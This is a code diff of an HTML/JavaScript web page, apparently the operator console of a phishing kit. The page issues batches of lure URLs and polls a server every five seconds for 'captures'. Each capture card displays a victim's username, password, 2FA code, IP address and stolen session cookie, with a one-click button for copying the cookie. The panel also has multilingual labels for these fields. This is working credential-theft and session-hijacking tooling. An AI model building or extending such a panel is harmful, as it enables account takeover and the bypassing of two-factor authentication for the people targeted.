@@ -1,68 +1,194 @@
 <!DOCTYPE html>
-<html lang="ja">
+<html lang="en">
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
 <meta name="robots" content="noindex">
-<title>URL 発行</title>
+<title>Console</title>
 <style>
-body{margin:0;background:#08090c;color:#e9ebf2;font-family:-apple-system,"Noto Sans JP",sans-serif;padding:22px 16px}
-h1{font-size:16px;margin:0 0 14px}
-.row{display:flex;gap:8px;margin-bottom:16px}
-input{width:70px;background:#0a0d12;border:1px solid #232932;border-radius:10px;
-  color:#e9ebf2;padding:12px;font-size:16px;outline:none;text-align:center;font-family:inherit}
-button{flex:1;border:0;border-radius:10px;padding:12px;font-size:14px;font-weight:800;color:#fff;
-  background:linear-gradient(140deg,#8f70ff,#5433e3);font-family:inherit;cursor:pointer}
+*{box-sizing:border-box}
+body{margin:0;background:#050a07;color:#e6f2ea;font-family:-apple-system,"Noto Sans JP",sans-serif;padding:16px;
+  background-image:radial-gradient(120% 60% at 50% -10%,#0d2a1a 0%,#050a07 60%)}
+.top{display:flex;align-items:center;gap:8px;margin-bottom:14px}
+h1{font-size:15px;margin:0;font-weight:800;letter-spacing:.3px;color:#86efac}
+.sp{flex:1}
+select{background:#0a1610;color:#86efac;border:1px solid #1c3d2a;border-radius:8px;
+  padding:6px 8px;font-size:11px;font-family:inherit;outline:none}
+button{border:0;border-radius:9px;padding:10px;font-size:12.5px;font-weight:800;color:#04120a;
+  background:linear-gradient(140deg,#4ade80,#16a34a);font-family:inherit;cursor:pointer}
 button:disabled{opacity:.5}
-#out{display:flex;flex-direction:column;gap:8px}
-.item{background:#0f1217;border:1px solid #1d222a;border-radius:10px;padding:10px}
-.url{font-family:ui-monospace,Menlo,monospace;font-size:10px;color:#8f97a6;
-  word-break:break-all;line-height:1.5;margin-bottom:8px}
+.row{display:flex;gap:8px;margin-bottom:14px}
+input{width:64px;background:#0a1610;border:1px solid #1c3d2a;border-radius:9px;color:#e6f2ea;
+  padding:10px;font-size:15px;outline:none;text-align:center;font-family:inherit}
+#out{display:flex;flex-direction:column;gap:8px;margin-bottom:22px}
+.item{background:#081410;border:1px solid #163324;border-radius:10px;padding:10px}
+.url{font-family:ui-monospace,Menlo,monospace;font-size:10px;color:#7fa38d;word-break:break-all;
+  line-height:1.5;margin-bottom:8px}
 .acts{display:flex;gap:6px}
-.acts button{font-size:11px;padding:7px;font-weight:700}
-.acts .cp{background:#1a2130}
-.acts .op{background:#16281f;color:#7ee2b0}
+.acts button{font-size:10.5px;padding:6px;font-weight:700;background:#12291d;color:#86efac}
+h2{font-size:12px;margin:0 0 10px;color:#7fa38d;font-weight:800;letter-spacing:.6px}
+.card{background:#081410;border:1px solid #163324;border-radius:11px;padding:11px;margin-bottom:9px}
+.card.hit{border-color:#22c55e;box-shadow:0 0 0 1px rgba(34,197,94,.3)}
+.hd{display:flex;align-items:center;gap:7px;margin-bottom:7px;flex-wrap:wrap}
+.tag{font-size:9px;font-weight:800;letter-spacing:.6px;padding:3px 7px;border-radius:99px;
+  background:#12291d;color:#86efac;border:1px solid #1c3d2a}
+.tag.f{background:#2a1214;color:#fca5a5;border-color:#4a2024}
+.tm{font-size:9.5px;color:#55705f;margin-left:auto}
+.kv{font-family:ui-monospace,Menlo,monospace;font-size:11px;color:#a7c9b6;word-break:break-all;
+  margin-bottom:4px}
+.kv b{color:#55705f;font-weight:600}
+.cp{font-size:10px;padding:5px 8px;background:#12291d;color:#86efac;border-radius:7px;margin-top:6px}
+.empty{font-size:11px;color:#55705f;padding:14px;text-align:center;border:1px dashed #163324;border-radius:10px}
 </style>
 </head>
 <body>
-<h1>URL 発行</h1>
+<div class="top">
+  <h1>CONSOLE</h1>
+  <div class="sp"></div>
+  <select id="lang"></select>
+</div>
+
 <div class="row">
   <input id="n" type="number" value="1" min="1" max="10">
-  <button id="go">発行</button>
+  <button id="go" data-i18n="issue" style="flex:1">Issue</button>
 </div>
 <div id="out"></div>
+
+<div class="top"><h2 data-i18n="captures">Captures</h2><div class="sp"></div>
+  <button id="clr" data-i18n="clear" style="padding:6px 10px;font-size:10.5px;background:#12291d;color:#86efac">Clear</button>
+</div>
+<div id="caps"><div class="empty" data-i18n="empty">No captures yet</div></div>
+
 <script>
+var L = {
+  en:{issue:"Issue",captures:"Captures",clear:"Clear",copy:"Copy",open:"Open",done:"Copied",empty:"No captures yet",fail:"Failed",login:"LOGIN",twofa:"2FA",acc:"account",none:"none"},
+  ja:{issue:"発行",captures:"取得情報",clear:"消去",copy:"コピー",open:"開く",done:"済",empty:"まだありません",fail:"失敗",login:"ログイン",twofa:"2FA",acc:"アカウント",none:"なし"},
+  es:{issue:"Generar",captures:"Capturas",clear:"Borrar",copy:"Copiar",open:"Abrir",done:"Copiado",empty:"Sin capturas",fail:"Error",login:"LOGIN",twofa:"2FA",acc:"cuenta",none:"ninguno"},
+  pt:{issue:"Gerar",captures:"Capturas",clear:"Limpar",copy:"Copiar",open:"Abrir",done:"Copiado",empty:"Nenhuma captura",fail:"Falhou",login:"LOGIN",twofa:"2FA",acc:"conta",none:"nenhum"},
+  fr:{issue:"Générer",captures:"Captures",clear:"Effacer",copy:"Copier",open:"Ouvrir",done:"Copié",empty:"Aucune capture",fail:"Échec",login:"LOGIN",twofa:"2FA",acc:"compte",none:"aucun"},
+  de:{issue:"Erzeugen",captures:"Captures",clear:"Leeren",copy:"Kopieren",open:"Öffnen",done:"Kopiert",empty:"Keine Captures",fail:"Fehler",login:"LOGIN",twofa:"2FA",acc:"Konto",none:"keins"},
+  id:{issue:"Buat",captures:"Tangkapan",clear:"Hapus",copy:"Salin",open:"Buka",done:"Disalin",empty:"Belum ada",fail:"Gagal",login:"LOGIN",twofa:"2FA",acc:"akun",none:"tidak ada"},
+  tr:{issue:"Oluştur",captures:"Yakalananlar",clear:"Temizle",copy:"Kopyala",open:"Aç",done:"Kopyalandı",empty:"Henüz yok",fail:"Başarısız",login:"LOGIN",twofa:"2FA",acc:"hesap",none:"yok"}
+};
+var langs=["en","ja","es","pt","fr","de","id","tr"];
+var lang = localStorage.getItem("lang") || "en";
+if (!L[lang]) lang = "en";
 var k = location.search;
+
+var sel = document.getElementById("lang");
+langs.forEach(function (c) {
+  var o = document.createElement("option");
+  o.value = c; o.textContent = c.toUpperCase();
+  sel.appendChild(o);
+});
+sel.value = lang;
+
+function t(x){ return (L[lang] && L[lang][x]) || x; }
+function apply() {
+  document.documentElement.lang = lang;
+  document.querySelectorAll("[data-i18n]").forEach(function (el) { el.textContent = t(el.dataset.i18n); });
+  render();
+}
+sel.onchange = function () { lang = this.value; localStorage.setItem("lang", lang); apply(); };
+
+var urls = [], caps = [];
+
+function render() {
+  var o = document.getElementById("out");
+  o.innerHTML = "";
+  urls.forEach(function (u) {
+    var el = document.createElement("div");
+    el.className = "item";
+    el.innerHTML = '<div class="url"></div><div class="acts"><button class="c"></button><button class="v"></button></div>';
+    el.querySelector(".url").textContent = u;
+    var c = el.querySelector(".c"); c.textContent = t("copy");
+    c.onclick = function () { navigator.clipboard.writeText(u); c.textContent = t("done"); };
+    var v = el.querySelector(".v"); v.textContent = t("open");
+    v.onclick = function () { open(u, "_blank"); };
+    o.appendChild(el);
+  });
+
+  var box = document.getElementById("caps");
+  if (!caps.length) { box.innerHTML = '<div class="empty">' + t("empty") + "</div>"; return; }
+  box.innerHTML = "";
+  caps.forEach(function (c) {
+    var d = document.createElement("div");
+    d.className = "card" + (c.cookie ? " hit" : "");
+    var h = document.createElement("div");
+    h.className = "hd";
+    var tag = document.createElement("span");
+    tag.className = "tag" + (c.type === "2fa" ? " f" : "");
+    tag.textContent = t(c.type === "2fa" ? "twofa" : "login");
+    h.appendChild(tag);
+    if (c.who) {
+      var w = document.createElement("span");
+      w.className = "tag";
+      w.textContent = c.who;
+      h.appendChild(w);
+    }
+    var tm = document.createElement("span");
+    tm.className = "tm";
+    tm.textContent = new Date(c.t).toLocaleTimeString();
+    h.appendChild(tm);
+    d.appendChild(h);
+
+    [["ID", c.ident], ["PW", c.pass], ["CODE", c.code], ["IP", c.ip]].forEach(function (p) {
+      if (!p[1]) return;
+      var kv = document.createElement("div");
+      kv.className = "kv";
+      kv.innerHTML = "<b>" + p[0] + ":</b> ";
+      kv.appendChild(document.createTextNode(p[1]));
+      d.appendChild(kv);
+    });
+
+    var ck = document.createElement("div");
+    ck.className = "kv";
+    ck.innerHTML = "<b>COOKIE:</b> ";
+    ck.appendChild(document.createTextNode(c.cookie || t("none")));
+    d.appendChild(ck);
+
+    if (c.cookie) {
+      var b = document.createElement("button");
+      b.className = "cp";
+      b.textContent = t("copy");
+      b.onclick = function () { navigator.clipboard.writeText(c.cookie); b.textContent = t("done"); };
+      d.appendChild(b);
+    }
+    box.appendChild(d);
+  });
+}
+
+function load() {
+  fetch("/captures" + k).then(function (r) { return r.json(); }).then(function (j) {
+    if (j.ok) { caps = j.list; render(); }
+  }).catch(function () {});
+}
+
 document.getElementById("go").onclick = function () {
   var b = this;
   b.disabled = true;
-  b.textContent = "発行中…";
   fetch("/gen" + k, {
     method: "POST",
     headers: { "Content-Type": "application/json" },
     body: JSON.stringify({ count: document.getElementById("n").value })
   }).then(function (r) { return r.json(); }).then(function (j) {
     b.disabled = false;
-    b.textContent = "発行";
-    if (!j.ok) return alert("失敗");
-    j.urls.forEach(function (u) {
-      var el = document.createElement("div");
-      el.className = "item";
-      el.innerHTML = '<div class="url"></div><div class="acts">' +
-        '<button class="cp">コピー</button><button class="op">開く</button></div>';
-      el.querySelector(".url").textContent = u;
-      el.querySelector(".cp").onclick = function () {
-        navigator.clipboard.writeText(u);
-        this.textContent = "済";
-      };
-      el.querySelector(".op").onclick = function () { open(u, "_blank"); };
-      document.getElementById("out").prepend(el);
-    });
-  }).catch(function () {
-    b.disabled = false;
-    b.textContent = "発行";
+    if (!j.ok) return alert(t("fail"));
+    urls = j.urls.concat(urls).slice(0, 40);
+    render();
+  }).catch(function () { b.disabled = false; });
+};
+
+document.getElementById("clr").onclick = function () {
+  fetch("/captures/clear" + k, { method: "POST" }).then(function () {
+    caps = [];
+    render();
   });
 };
+
+apply();
+load();
+setInterval(load, 5000);
 </script>
 </body>
 </html>
